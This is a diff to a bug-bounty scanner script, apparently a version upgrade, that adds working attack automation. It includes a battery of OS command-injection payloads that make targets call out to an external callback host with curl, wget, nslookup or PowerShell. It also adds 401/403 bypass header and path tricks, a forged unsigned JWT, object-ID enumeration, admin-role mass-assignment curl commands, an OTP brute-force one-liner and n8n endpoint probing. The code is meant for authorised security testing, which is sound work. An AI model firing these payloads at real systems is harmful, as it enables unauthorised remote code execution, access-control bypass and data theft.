@@ -461,7 +461,7 @@ except ImportError:
     HAS_PLAYWRIGHT = False
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.9.2"
+VERSION  = "5.9.5"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -1837,6 +1837,22 @@ SQLI_TIME_PROBES = [
 ]
 CMDI_TIME_PROBES = [";sleep %d", "|sleep %d", "`sleep %d`", "$(sleep %d)",
                     "&&sleep %d", "||sleep %d", "%0asleep %d", ";ping -c %d 127.0.0.1"]
+# OOB command-injection battery — every common separator × bypass technique.
+# {h} = full http URL to our OAST (token in the sub-domain), {d} = bare OOB host
+# (for DNS-only egress via nslookup/ping/host). A single callback = proof of RCE.
+# Grounded in HackTricks "Command Injection" + PayloadsAllTheThings/Command_Injection.
+CMDI_OOB_BYPASS = [
+    ";curl {h}", "|curl {h}", "||curl {h}", "&&curl {h}", "&curl {h}",
+    "`curl {h}`", "$(curl {h})", "\n curl {h}", "%0acurl {h}", "%0d%0acurl {h}",
+    ";wget {h}", "|wget -q {h}",
+    ";curl${{IFS}}{h}", ";curl$IFS$9{h}", "|curl%09{h}",          # space bypass ($IFS / tab)
+    ";{{curl,{h}}}",                                                # brace expansion
+    ";c\\url {h}", ";cu''rl {h}", ";cu\"\"rl {h}",                # token-break quoting
+    ";nslookup {d}", "|nslookup {d}", "`nslookup {d}`", "$(nslookup {d})",  # DNS-only egress
+    ";host {d}", ";ping -c1 {d}",
+    ";powershell -c \"curl {h}\"", "|powershell iwr {h}",          # Windows
+    "';curl {h};'", "\";curl {h};\"",                              # break out of a quoted arg
+]
 NOSQLI_PROBES = [
     ("[$ne]", "x"), ("[$gt]", ""), ("[$regex]", ".*"),
 ]
@@ -2010,9 +2026,38 @@ def deep_sqli_param(url: str, param: str, base_status: int, base_len: int,
 
 
 def deep_cmdi_param(url: str, param: str, oob: str, active: bool) -> Optional[dict]:
-    """Command injection: OOB (if callback) + time-based. Active only."""
+    """Command injection. Active only.
+      (1) OOB battery — fire every bypass variant with a unique token; a callback to
+          our OAST is machine-proof of RCE (verified later via OOB.hit → zero-FP).
+      (2) time-based fallback when no OOB listener — a review-level lead."""
     if not active:
         return None
+    # (1) OOB bypass battery — the real proof path
+    if oob:
+        marker = _rand_marker("cmdi")
+        d = oob.split("://", 1)[-1].strip("/")          # bare host for DNS-only payloads
+        h = f"http://{marker}.{d}/{marker}"             # http URL, token in sub-domain
+        d_tok = f"{marker}.{d}"
+        dispatched = 0
+        for tmpl in CMDI_OOB_BYPASS:
+            payload = tmpl.format(h=h, d=d_tok)
+            try:
+                http_get(_set_param(url, param, payload), timeout=8, follow=False)
+                dispatched += 1
+            except Exception:
+                pass
+        if dispatched:
+            return {"severity": "Critical", "category": "rce",
+                    "title": f"OS command injection — OOB battery fired in '{param}'",
+                    "url": _set_param(url, param, ";curl " + h),
+                    "oob_token": marker,
+                    "detail": f"Fired {dispatched} command-injection bypass payloads into '{param}' "
+                              f"(separators, $IFS/tab, brace-expansion, backticks, $(), newline, quote-break, "
+                              f"DNS-only, Windows) each embedding token {marker}. A callback to {oob} "
+                              f"CONFIRMS RCE; no callback = not confirmed (not reported under --confirmed-only).",
+                    "command": f'# watch interactsh/Collaborator for {marker} — see Payloads/command_injection.txt',
+                    "remediation": "Never pass user input to a shell; use exec-array APIs with a fixed binary + args; strip shell metacharacters."}
+    # (2) time-based fallback (no OOB listener) — review-level lead, confirm by hand/OOB
     baseline_url = _set_param(url, param, "1")
     for tmpl in CMDI_TIME_PROBES[:6]:
         probe = _set_param(url, param, "1" + tmpl % 5)
@@ -2021,7 +2066,7 @@ def deep_cmdi_param(url: str, param: str, oob: str, active: bool) -> Optional[di
                     "title": f"OS command injection (time-based) in '{param}'",
                     "url": probe,
                     "detail": f"`{tmpl % 5}` delayed the response ~5s (Welch t>3). Likely shell exec of "
-                              "user input. Confirm with an OOB callback before reporting.",
+                              "user input. Re-run with an OOB listener (--oob-confirm) to auto-prove it.",
                     "command": f'curl -s "{probe.replace("sleep 5","id")}"   # swap sleep→id, then OOB-confirm',
                     "remediation": "Never pass user input to a shell; use exec-array APIs with a fixed binary + args."}
     return None
@@ -2458,6 +2503,253 @@ def _similar(a: str, b: str, tol: float = 0.05) -> bool:
 _PRIVATE_EP_RE = re.compile(
     r'/(me|account|profile|user|users|setting|credential|memory|preference|'
     r'notification|storage|billing|payment|order|invoice|token|secret|session)s?\b', re.I)
+
+# ── Expanded SAFE API auto-testing (GET/HEAD/OPTIONS only) ────────────────────
+# Automates the "test these by hand" API playbook with read-only probes grounded
+# in current API-hacking writeups (OWASP API Top-10, PortSwigger, HackTricks 403/401
+# bypasses, Unit42 BOLA automation). HARD RULE: we never send a blind state-changing
+# verb (PUT/POST/PATCH/DELETE) — mass-assignment/writes stay manual with a ready curl.
+_UUID_RE = re.compile(r'[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}', re.I)
+_PRIV_FIELD_RE = re.compile(
+    r'"(?:is[_-]?admin|admin|role|roles|is[_-]?staff|is[_-]?superuser|permission|'
+    r'permissions|scope|scopes|plan|tier|verified|email[_-]?verified|balance|credit|'
+    r'quota|owner|group[_-]?id|org[_-]?id|tenant[_-]?id|account[_-]?type)"\s*:', re.I)
+_FAKE_BEARER = "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJzdWIiOiJib3VudHktcmVjb24ifQ."
+
+def _body_of(bo):          # bytes → capped str
+    return bo.decode("utf-8", "replace")[:40000] if bo else ""
+
+def _authz_bypass_variants(url: str):
+    """(label, url, extra_headers) read-only 401/403 bypass attempts — GET only."""
+    from urllib.parse import urlsplit
+    sp = urlsplit(url); path = sp.path or "/"; q = ("?" + sp.query) if sp.query else ""
+    origin = f"{sp.scheme}://{sp.netloc}"
+    out = []
+    # path-normalisation / case / encoding tricks (each still a GET to a URL variant)
+    pv = []
+    if not path.endswith("/"): pv.append(path + "/")
+    pv += [path + "/.", path + "/..;/", "/%2e" + path, path + "%20", path + "%09",
+           path + "..;/", path + ";/", path + "/~", path.upper() if path != path.upper() else None,
+           "//" + path.lstrip("/"), path + ".json"]
+    for p in pv:
+        if p: out.append(("path:" + p, origin + p + q, {}))
+    # reverse-proxy / trust-header rewrites (sent to the ORIGINAL blocked url)
+    for hk, hv in [("X-Original-URL", path), ("X-Rewrite-URL", path),
+                   ("X-Forwarded-For", "127.0.0.1"), ("X-Forwarded-Host", "localhost"),
+                   ("X-Originating-IP", "127.0.0.1"), ("X-Remote-IP", "127.0.0.1"),
+                   ("X-Client-IP", "127.0.0.1"), ("X-Custom-IP-Authorization", "127.0.0.1"),
+                   ("X-Original-Host", "localhost")]:
+        out.append(("hdr:" + hk, url, {hk: hv}))
+    return out[:22]
+
+def api_deep_probe(result, base_url: str, auth_a: dict = None, allow_enum: bool = True) -> list:
+    """SAFE, read-only auto-tests for every discovered /api/ endpoint:
+      (A) broken auth  — a GARBAGE bearer token still returns private data
+      (B) 401/403 authz bypass — a path/header variant unlocks a blocked endpoint
+      (C) BOLA / object enumeration — neighbour IDs return other valid objects
+      (D) mass-assignment LEAD — privileged fields in the object shape (write stays manual)
+    All GET/HEAD only. (A)-(C) emit CONFIRMED/REVIEW; (D) is a manual lead with a curl."""
+    findings = []
+    eps = _api_endpoints_for(result, base_url)
+    for url in eps:
+        path = urlparse(url).path
+        # baseline unauth GET
+        try:
+            b_st, b_h, b_bo = http_get(url, follow=False, timeout=10)
+        except Exception:
+            continue
+        b_body = _body_of(b_bo)
+        b_ct = (b_h.get("content-type") or "").lower()
+        b_json = ("json" in b_ct) or b_body.strip()[:1] in "[{"
+        keys = _sensitive_keys_in(b_body)
+
+        # (A) broken auth — garbage token accepted (only meaningful if it 200s w/ data)
+        if b_st in (401, 403):
+            try:
+                g_st, g_h, g_bo = http_get(url, headers={"Authorization": _FAKE_BEARER}, follow=False, timeout=10)
+                g_body = _body_of(g_bo)
+                if g_st == 200 and (("json" in (g_h.get("content-type") or "").lower()) or g_body.strip()[:1] in "[{") \
+                        and _sensitive_keys_in(g_body) and not _AUTHWALL_RE.search(g_body):
+                    findings.append({
+                        "severity": "High", "category": "broken-auth",
+                        "title": f"API accepts an invalid/forged token: {path}",
+                        "url": url,
+                        "evidence": f"Blocked ({b_st}) with no auth, but a FORGED '{_FAKE_BEARER[:28]}…' token → HTTP 200 JSON with {', '.join(_sensitive_keys_in(g_body))}.",
+                        "exploit": {"verdict": "yes", "impact": "Authentication not verified — any bearer string is accepted.",
+                            "steps": [f"curl -s '{url}' -H 'Authorization: {_FAKE_BEARER}'"]},
+                        "remediation": "Verify token signature/expiry server-side; reject malformed/unsigned tokens."})
+            except Exception:
+                pass
+
+            # (B) 401/403 authz bypass — read-only path/header variants
+            for label, vurl, vhdr in _authz_bypass_variants(url):
+                try:
+                    v_st, v_h, v_bo = http_get(vurl, headers=vhdr or None, follow=False, timeout=8)
+                except Exception:
+                    continue
+                v_body = _body_of(v_bo)
+                v_json = ("json" in (v_h.get("content-type") or "").lower()) or v_body.strip()[:1] in "[{"
+                if v_st == 200 and v_json and _sensitive_keys_in(v_body) and not _AUTHWALL_RE.search(v_body):
+                    curl = (f"curl -s '{vurl}'" + ("".join(f" -H '{k}: {val}'" for k, val in (vhdr or {}).items())))
+                    findings.append({
+                        "severity": "High", "category": "authz-bypass",
+                        "title": f"403/401 authorization bypass on {path} via {label.split(':')[0]}",
+                        "url": vurl,
+                        "evidence": f"Original returns {b_st}; variant `{label}` → HTTP 200 JSON with {', '.join(_sensitive_keys_in(v_body))}.",
+                        "exploit": {"verdict": "yes", "impact": "Access-control check bypassed by request normalisation/trust-header; private data exposed.",
+                            "steps": [curl]},
+                        "remediation": "Normalise the path before authorizing; never trust X-Original-URL/X-Rewrite-URL/X-Forwarded-* from clients."})
+                    break   # one confirmed bypass per endpoint is enough
+
+        # (C) BOLA / object enumeration — only on endpoints that expose data
+        if allow_enum and b_st == 200 and b_json and keys:
+            m = re.search(r'/(\d{1,12})(?=/|$)', path)
+            hdr = auth_a or None
+            if m:
+                base_id = int(m.group(1)); hit = []
+                for nid in (base_id - 1, base_id + 1, base_id + 2):
+                    if nid < 0: continue
+                    nurl = url.replace(f"/{base_id}", f"/{nid}", 1)
+                    try:
+                        n_st, n_h, n_bo = http_get(nurl, headers=hdr, follow=False, timeout=8)
+                    except Exception:
+                        continue
+                    n_body = _body_of(n_bo)
+                    n_json = ("json" in (n_h.get("content-type") or "").lower()) or n_body.strip()[:1] in "[{"
+                    if n_st == 200 and n_json and _sensitive_keys_in(n_body) and not _similar(n_body, b_body):
+                        hit.append(nid)
+                if hit:
+                    findings.append({
+                        "severity": "High", "category": "idor",
+                        "title": f"BOLA/IDOR — neighbouring object IDs are reachable: {path}",
+                        "url": url,
+                        "evidence": f"Changing the id {base_id} → {hit} returns different valid objects with sensitive keys "
+                                    f"({'authenticated as A' if hdr else 'with no/one credential'}). Predictable-ID enumeration.",
+                        "exploit": {"verdict": "yes" if not hdr else "manual",
+                            "impact": "Objects are addressable by guessable ID without per-object authorization → mass data access.",
+                            "steps": [f"for i in $(seq {max(0,base_id-3)} {base_id+3}); do curl -s '{url.replace('/'+str(base_id),'/\'$i\'',1)}'"
+                                      + (f" -H 'Authorization: …'" if hdr else "") + "; done"]},
+                        "remediation": "Authorize every object against the caller; prefer unguessable IDs AND enforce ownership."})
+            elif _UUID_RE.search(path):
+                findings.append({
+                    "severity": "Low", "category": "idor",
+                    "title": f"UUID-addressed object — verify per-object authz: {path}",
+                    "url": url,
+                    "evidence": "Endpoint is keyed by a UUID; UUIDs raise enumeration cost but are NOT an access control. Confirm with a 2nd account.",
+                    "exploit": {"verdict": "manual", "impact": "Possible BOLA if the UUID of another user's object is leaked elsewhere.",
+                        "steps": [f"# Grab another account's object UUID (from its own responses), then: curl -s '{url}' as account A"]},
+                    "remediation": "Enforce ownership on every object fetch regardless of identifier format."})
+
+        # (D) mass-assignment LEAD — privileged fields in the shape (we DO NOT write)
+        if b_st == 200 and b_json and _PRIV_FIELD_RE.search(b_body):
+            priv = sorted({x.strip('": ').lower() for x in _PRIV_FIELD_RE.findall(b_body)})[:6]
+            # only a lead when the endpoint also advertises a write verb
+            try:
+                _os, _oh, _ = http_get(url, method="OPTIONS", follow=False, timeout=6)
+                allow = (_oh.get("allow") or _oh.get("access-control-allow-methods") or "").upper()
+            except Exception:
+                allow = ""
+            if any(v in allow for v in ("PUT", "POST", "PATCH")):
+                findings.append({
+                    "severity": "Low", "category": "mass-assignment",
+                    "title": f"Mass-assignment lead — privileged fields on a writable object: {path}",
+                    "url": url,
+                    "evidence": f"Object exposes privileged field(s) {priv} and advertises {allow}. Writes are NOT auto-sent (could corrupt data).",
+                    "exploit": {"verdict": "manual",
+                        "impact": "If the write accepts these fields, a user may escalate (e.g. set role/isAdmin/balance).",
+                        "steps": [f"# WITH YOUR OWN account, try adding one privileged field to the body:",
+                                  f"curl -s -X PATCH '{url}' -H 'Authorization: <you>' -H 'Content-Type: application/json' "
+                                  f"-d '{{\"{priv[0] if priv else 'role'}\": \"admin\"}}'   # then re-read to confirm it stuck"]},
+                    "remediation": "Server-side allow-list writable fields; never bind request bodies straight to the model."})
+    return findings
+
+# n8n REST endpoints that have historically been reachable pre-auth / leak config.
+_N8N_UNAUTH_PATHS = ["/rest/settings", "/healthz", "/healthz/readiness", "/metrics",
+                     "/rest/login", "/types/nodes.json", "/rest/active-workflows",
+                     "/rest/settings/credentials", "/webhook-test/", "/form/"]
+# Known n8n advisories (version-gated). Verify the live version before claiming any.
+_N8N_CVES = [
+    ("CVE-2026-21858", "< 1.121.0", "Critical", "Unauthenticated arbitrary file read via webhook/file handling (CVSS 10)."),
+    ("CVE-2026-65014", "< 2.27.4 / < 2.28.0", "Medium", "DELETE /rest/test-webhook/:id registered before auth middleware — unauth cancel of a test webhook."),
+    ("CVE-2026-54307", "< 2.26.2", "Medium", "Broken authorization in the public API (authenticated Editor on a shared workflow)."),
+    ("CVE-2026-56348", "< 2.26.2", "Medium", "Credential exfiltration via /rest/dynamic-node-parameters/options (authenticated)."),
+]
+def _n8n_vt(v):
+    """Lenient version→tuple: pulls the first numeric triplet out of any string
+    (handles '< 1.121.0', '2.27.4', 'v1.2'). Separate from the strict _ver_tuple."""
+    nums = re.findall(r'\d+', v or "")
+    return tuple(int(x) for x in nums[:3]) if nums else ()
+
+def n8n_probe(base_url: str, result=None) -> list:
+    """n8n-specific SAFE probe: fingerprint, read-only hit known REST endpoints, and
+    map the live version to published advisories. No state-changing requests."""
+    from urllib.parse import urlsplit
+    sp = urlsplit(base_url); origin = f"{sp.scheme or 'https'}://{sp.netloc}"
+    findings = []
+    # fingerprint + version from /rest/settings (public frontend settings on many installs)
+    is_n8n = False; version = ""
+    try:
+        st, hh, bo = http_get(origin + "/rest/settings", follow=False, timeout=10)
+        body = _body_of(bo)
+        if st == 200 and ("n8n" in body.lower() or "versionCli" in body or "instanceId" in body):
+            is_n8n = True
+            mv = re.search(r'"versionCli"\s*:\s*"([^"]+)"', body) or re.search(r'"version"\s*:\s*"(\d+\.\d+\.\d+)"', body)
+            version = mv.group(1) if mv else ""
+            leaked = _sensitive_keys_in(body) or ([ "instanceId" ] if "instanceId" in body else [])
+            findings.append({
+                "severity": "Medium" if leaked else "Low", "category": "api-surface",
+                "title": "n8n /rest/settings readable without authentication",
+                "url": origin + "/rest/settings",
+                "evidence": f"HTTP 200 exposes instance config{f' (version {version})' if version else ''}"
+                            f"{'; keys: ' + ', '.join(leaked) if leaked else ''}.",
+                "exploit": {"verdict": "yes", "impact": "Instance configuration/version disclosed pre-auth — aids targeting.",
+                    "steps": [f"curl -s '{origin}/rest/settings'"]},
+                "remediation": "Restrict /rest/settings to authenticated sessions; avoid leaking version/config."})
+    except Exception:
+        pass
+    if not is_n8n:
+        # cheap secondary fingerprint on the root
+        try:
+            st, hh, bo = http_get(origin + "/", timeout=8)
+            if "n8n" in (_body_of(bo).lower() + (hh.get("x-powered-by","")).lower()):
+                is_n8n = True
+        except Exception:
+            pass
+    if not is_n8n:
+        return findings
+    # read-only sweep of historically-pre-auth endpoints
+    for p in _N8N_UNAUTH_PATHS:
+        try:
+            st, hh, bo = http_get(origin + p, follow=False, timeout=8)
+        except Exception:
+            continue
+        body = _body_of(bo); ct = (hh.get("content-type") or "").lower()
+        if st == 200 and p not in ("/rest/settings",) and (("json" in ct and body.strip()[:1] in "[{") or p in ("/metrics", "/healthz")):
+            sev = "Medium" if _sensitive_keys_in(body) else "Low"
+            findings.append({
+                "severity": sev, "category": "api-surface",
+                "title": f"n8n endpoint reachable unauthenticated: {p}",
+                "url": origin + p,
+                "evidence": f"HTTP 200 {ct or ''}{'; sensitive keys: ' + ', '.join(_sensitive_keys_in(body)) if _sensitive_keys_in(body) else ''}.",
+                "exploit": {"verdict": "yes" if _sensitive_keys_in(body) else "manual",
+                    "impact": "Information/endpoint exposed without a session.",
+                    "steps": [f"curl -s '{origin + p}'"]},
+                "remediation": "Place every /rest/ route behind auth middleware; expose /metrics only internally."})
+    # version → CVE mapping (review leads; verify before reporting)
+    if version:
+        vt = _n8n_vt(version)
+        for cid, rng, sev, desc in _N8N_CVES:
+            bound = _n8n_vt(rng.split("/")[0])
+            if vt and bound and vt < bound:
+                findings.append({
+                    "severity": sev, "category": "cve",
+                    "title": f"n8n {version} may be affected by {cid} ({rng})",
+                    "url": origin,
+                    "evidence": f"Live version {version} < {rng}. {desc}",
+                    "exploit": {"verdict": "manual", "impact": desc,
+                        "steps": [f"# Confirm against the official n8n advisory for {cid} before reporting (version-gated)."]},
+                    "remediation": "Upgrade n8n to a fixed release."})
+    return findings
 
 
 # ── NEW: Wayback canary parameter extraction ──────────────────────────────────
@@ -4286,6 +4578,9 @@ FRAMEWORK_MAP = {
     "access-bypass":       ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
     "missing-authz":       ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-01"),
     "api-surface":         ("T1595 Active Scanning",            "A01:2021 Broken Access Control",   "WSTG-CONF-06"),
+    "broken-auth":         ("T1190 Exploit Public-Facing App",  "API2:2023 Broken Authentication",  "WSTG-ATHN-04"),
+    "authz-bypass":        ("T1190 Exploit Public-Facing App",  "A01:2021 Broken Access Control",   "WSTG-ATHZ-02"),
+    "mass-assignment":     ("T1190 Exploit Public-Facing App",  "API3:2023 Broken Object Property",  "WSTG-INPV-18"),
     "cve-feed":            ("T1595.002 Vulnerability Scanning", "A06:2021 Vulnerable Components",   "WSTG-INFO-09"),
 }
 
@@ -4656,6 +4951,75 @@ def generate_markdown(result: ScanResult, out_path: Path):
 
 def generate_json(result: ScanResult, out_path: Path):
     out_path.write_text(json.dumps(asdict(result), indent=2, ensure_ascii=False), encoding="utf-8")
+
+
+def combine_reports(src_dir: Path, out_dir: Path, stem: str,
+                    html: bool = True, sarif: bool = False):
+    """Merge every *.json scan report in src_dir into ONE combined report.
+    Findings are tagged with their host and de-duplicated; recon lists are unioned;
+    per-host AI analyses are concatenated. FP policy is inherited from the source
+    reports (run the per-host scans with --confirmed-only for a clean merge)."""
+    out_dir.mkdir(parents=True, exist_ok=True)
+    files = sorted(p for p in src_dir.glob("*.json")
+                   if not p.name.startswith(stem) and "combined" not in p.name)
+    if not files:
+        RAW.print(f"  [yellow]No *.json reports found in {src_dir}[/yellow]"
+                  if HAS_RICH else f"  No *.json reports found in {src_dir}")
+        return
+    merged = ScanResult(target="")
+    hosts, seen = [], set()
+    subs, lives, eps, params = set(), [], set(), set()
+    waf, ai_parts, plan_parts = {}, [], []
+    for fp in files:
+        try:
+            data = json.loads(fp.read_text(encoding="utf-8"))
+        except Exception:
+            continue
+        host = data.get("target") or fp.stem
+        if host not in hosts:
+            hosts.append(host)
+        subs.update(data.get("subdomains") or [])
+        for lh in (data.get("live_hosts") or []):
+            if lh not in lives: lives.append(lh)
+        eps.update(data.get("endpoints") or [])
+        params.update(data.get("parameters") or [])
+        waf.update(data.get("waf_detected") or {})
+        if data.get("ai_analysis"):
+            ai_parts.append(f"### {host}\n\n{data['ai_analysis']}")
+        if data.get("ai_plan"):
+            plan_parts.append(f"### {host}\n\n{data['ai_plan']}")
+        for f in (data.get("findings") or []):
+            f = dict(f)
+            f["host"] = host
+            key = (host, f.get("category"), f.get("title"), f.get("url"))
+            if key in seen:
+                continue
+            seen.add(key)
+            # make the host obvious in the single report
+            if host and host not in (f.get("title") or ""):
+                f["title"] = f"[{host}] {f.get('title','')}".strip()
+            merged.findings.append(f)
+    merged.target = f"{len(hosts)} hosts — " + ", ".join(hosts)
+    merged.subdomains = sorted(subs)
+    merged.live_hosts = lives
+    merged.endpoints = sorted(eps)
+    merged.parameters = sorted(params)
+    merged.waf_detected = waf
+    merged.ai_analysis = ("\n\n---\n\n".join(ai_parts)) if ai_parts else ""
+    merged.ai_plan = ("\n\n---\n\n".join(plan_parts)) if plan_parts else ""
+    sev = lambda s: sum(1 for f in merged.findings if f.get("severity") == s)
+    merged.summary = {"total": len(merged.findings), "critical": sev("Critical"),
+                      "high": sev("High"), "medium": sev("Medium"),
+                      "low": sev("Low"), "passed": 0}
+    md = out_dir / f"{stem}.md"
+    generate_markdown(merged, md)
+    generate_json(merged, out_dir / f"{stem}.json")
+    RAW.print(f"\n📄 Combined report ({len(hosts)} hosts, {len(merged.findings)} findings): {md}")
+    if html:
+        generate_html(merged, out_dir / f"{stem}.html")
+        RAW.print(f"📄 HTML    : {out_dir / (stem + '.html')}")
+    if sarif:
+        generate_sarif(merged, out_dir / f"{stem}.sarif")
 
 # SARIF severity → level mapping (code-scanning ingestion).
 _SARIF_LEVEL = {"Critical": "error", "High": "error",
@@ -5221,13 +5585,19 @@ def verify_finding(f: dict, domain: str):
     if verdict == "no":
         return ("rejected", "verdict", "detector marked it not reportable on its own")
 
-    # SSRF: if we own the OOB listener, a callback for this finding's token = proof
+    # ANY finding carrying an OOB token: a real callback to OUR listener is machine-proof.
+    # Covers blind SSRF / RCE (command-injection battery) / XXE uniformly — zero-FP.
+    token = f.get("oob_token")
+    if token and OOB.enabled:
+        if OOB.hit(token):
+            return ("confirmed", "oob-callback",
+                    f"our OAST listener received a callback for token {token} — {cat.upper()} confirmed out-of-band")
+        if cat in ("ssrf", "rce", "xxe", "cmdi"):
+            return ("rejected", "no-oob",
+                    "no callback reached our OAST listener — blind-only, treat as not exploitable")
+
+    # SSRF without our own listener: fall back to detector verdict / manual OOB
     if cat == "ssrf":
-        token = f.get("oob_token")
-        if OOB.enabled and token:
-            if OOB.hit(token):
-                return ("confirmed", "oob-callback", f"our OAST listener received a callback for token {token} — SSRF confirmed")
-            return ("rejected", "no-oob", "no callback reached our OAST listener — not exploitable (or filtered)")
         if verdict == "yes":
             return ("confirmed", "detector-confirmed", "actively confirmed at detection")
         return ("review", "needs-oob", "OOB probe dispatched — check your interactsh/OAST listener for the token")
@@ -5959,6 +6329,45 @@ cookie flags alone.
 """
 
 
+def _residual_manual_md(result: "ScanResult", domain: str, base_url: str) -> str:
+    """The SHORT by-hand appendix for the single report: only the checks the
+    scanner cannot safely automate itself — they need YOUR authenticated test
+    accounts (writes, MFA/session logic, cross-account proof). Everything else in
+    the old playbook is now executed automatically by the scan."""
+    eps = [e for e in (result.endpoints or []) if "/api/" in e][:12]
+    ep_list = "\n".join(f"- `{e}`" for e in eps) or "- (none discovered)"
+    return f"""---
+
+## 🔑 Remaining by-hand checks (need YOUR test accounts) — {domain}
+
+> The scan already auto-tested missing-authz, broken-auth (forged token), 401/403
+> bypass, BOLA/ID-enumeration, SSRF, SSTI, SQLi and the OOB command-injection
+> battery. These last items need two real accounts / a write you must authorise,
+> so they stay manual by design (the scanner never fires blind writes).
+
+**Mass-assignment (write):** for each writable object, add a privileged field and re-read:
+```bash
+curl -s -X PATCH '{base_url}/api/<object>' -H 'Authorization: <you>' \\
+  -H 'Content-Type: application/json' -d '{{"role":"admin","is_admin":true}}'   # then GET it back
+```
+**Cross-account IDOR/BOLA proof:** re-run the scan with `--auth-a` and `--auth-b`
+(two of your accounts) to auto-diff; or by hand swap account-B's object id into an
+account-A request and confirm A sees B's data.
+
+**Auth / MFA / rate-limit (your own accounts):**
+- MFA skip — after user+pass, request `/dashboard` directly, skipping `/mfa/verify`.
+- OTP / token brute — `ffuf -w <(seq -w 000000 999999) -u {base_url}/api/verify-otp -X POST -d '{{"otp":"FUZZ"}}' -fc 400,429 -t 5`
+- Password-reset — host-header injection into the reset link; token reuse / no-expiry.
+
+**API endpoints worth manual review:**
+{ep_list}
+
+*Never submit alone: missing headers, SPF/DKIM/DMARC, GraphQL introspection, version
+banners w/o a working CVE, clickjacking on non-sensitive pages, CORS `*` w/o creds,
+self-XSS, open-redirect w/o an ATO chain.*
+"""
+
+
 def generate_manual_playbook(result: "ScanResult", domain: str, base_url: str,
                              scan_urls: list, tool_rows: list, out_path: Path):
     out_path.write_text(_manual_md(result, domain, base_url, scan_urls, tool_rows),
@@ -5970,7 +6379,11 @@ def main():
         description=f"bounty_recon.py v{VERSION} — Bug Bounty Passive Recon & Misconfiguration Scanner",
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
-    ap.add_argument("-t","--target",          required=True, help="Target domain (e.g. example.com)")
+    ap.add_argument("-t","--target",          required=False, help="Target domain (e.g. example.com)")
+    ap.add_argument("--combine",              default="", metavar="DIR",
+                    help="Don't scan — merge every *.json report in DIR into ONE combined "
+                         ".md/.html/.json (per-host findings tagged, de-duplicated). Pair with a "
+                         "scan loop that wrote --confirmed-only JSON per host to get one clean report.")
     ap.add_argument("--url",                  help="Override base URL for scanning")
     ap.add_argument("--cors-origin",          action="append", default=[], dest="cors_origins")
     ap.add_argument("--nuclei",               action="store_true", help="Run nuclei")
@@ -6015,7 +6428,8 @@ def main():
     ap.add_argument("--update-templates",     action="store_true", dest="update_templates",
                     help="Run `nuclei -update-templates` before scanning (grab the newest CVE templates)")
     ap.add_argument("--manual",               action="store_true",
-                    help="Write a per-target MANUAL testing playbook (one-liners, bypass matrix, chaining)")
+                    help="Append the short by-hand appendix (credential-only checks) to the single "
+                         "report. The old separate _MANUAL.md is gone — its techniques now run automatically.")
     ap.add_argument("--tools",                action="store_true",
                     help="Audit installed offensive CLIs + print target-wired one-liners")
     ap.add_argument("--install-missing",      action="store_true", dest="install_missing",
@@ -6033,9 +6447,11 @@ def main():
     ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules")
     # ── v5.9.2: API endpoint auto-exploit (GET/OPTIONS only; never blind writes) ─
     ap.add_argument("--api-exploit",          action="store_true", dest="api_exploit",
-                    help="Auto-test discovered /api/ endpoints: unauthenticated data exposure "
-                         "(missing authz) + advertised write methods (OPTIONS). GET/OPTIONS only — "
-                         "never fires blind PUT/POST/DELETE. Auto-on under --redteam.")
+                    help="Auto-test discovered /api/ endpoints: missing authz, broken auth "
+                         "(forged token accepted), 401/403 bypass (path+header tricks), BOLA/ID "
+                         "enumeration, mass-assignment leads, advertised write methods, and an "
+                         "n8n REST probe w/ version→CVE. GET/HEAD/OPTIONS only — never fires blind "
+                         "PUT/POST/DELETE. Auto-on under --redteam.")
     ap.add_argument("--auth-a",               action="append", dest="auth_a", metavar="HEADER",
                     help="Account-A auth header for 2-account IDOR/BOLA auto-diff, e.g. "
                          "--auth-a 'Cookie: session=...' (repeatable). Needs --auth-b too.")
@@ -6083,6 +6499,14 @@ def main():
     ap.add_argument("--min-confidence",       type=float, default=0.8, dest="min_confidence")
     args = ap.parse_args()
 
+    # ── Combine mode: merge per-host JSON reports into ONE report, then exit ──
+    if args.combine:
+        combine_reports(Path(args.combine), Path(args.out_dir or "."),
+                        args.out or "combined", html=args.html, sarif=args.sarif)
+        return
+    if not args.target:
+        ap.error("-t/--target is required (unless --combine is used)")
+
     # ── Scan profiles: convenience bundles of module flags + safety gate ──────
     if args.profile == "passive":
         # Read-only recon only: no injection, no active probes.
@@ -6104,6 +6528,7 @@ def main():
         args.access_bypass = args.tls_downgrade = True
         args.all_hosts = True
         args.verify = True
+        args.active = True        # intrusive injection ON: time-based + the OOB cmdi battery
         args.oob_confirm = True   # auto-confirm blind SSRF/RCE if interactsh-client is present
         args.api_exploit = True   # auto-test discovered API endpoints (GET/OPTIONS only)
 
@@ -6494,10 +6919,17 @@ def main():
     if getattr(args, "api_exploit", False):
         ui.phase("19c. API Endpoint Auto-Exploit")
         n0 = len(all_findings)
-        for f in auto_test_api_endpoints(result, base_url):
-            all_findings.append(f)
         auth_a = _header_list_to_dict(getattr(args, "auth_a", None))
         auth_b = _header_list_to_dict(getattr(args, "auth_b", None))
+        for f in auto_test_api_endpoints(result, base_url):
+            all_findings.append(f)
+        # expanded safe auto-tests: broken-auth, 401/403 bypass, BOLA enum, mass-assign leads
+        console.print("  deep API probe: broken-auth · 403/401 bypass · BOLA/ID enum · mass-assign leads [GET/HEAD only]")
+        for f in api_deep_probe(result, base_url, auth_a=auth_a or None, allow_enum=True):
+            all_findings.append(f)
+        # n8n-specific REST probe + version→CVE mapping (fires only if the host is n8n)
+        for f in n8n_probe(base_url, result):
+            all_findings.append(f)
         if auth_a and auth_b:
             console.print("  2-account IDOR/BOLA auto-diff (GET-only) enabled")
             for f in auto_idor_diff(result, base_url, auth_a, auth_b):
@@ -6506,7 +6938,7 @@ def main():
             console.print("  [dim]--auth-a and --auth-b are both required for the IDOR auto-diff; skipping it.[/dim]"
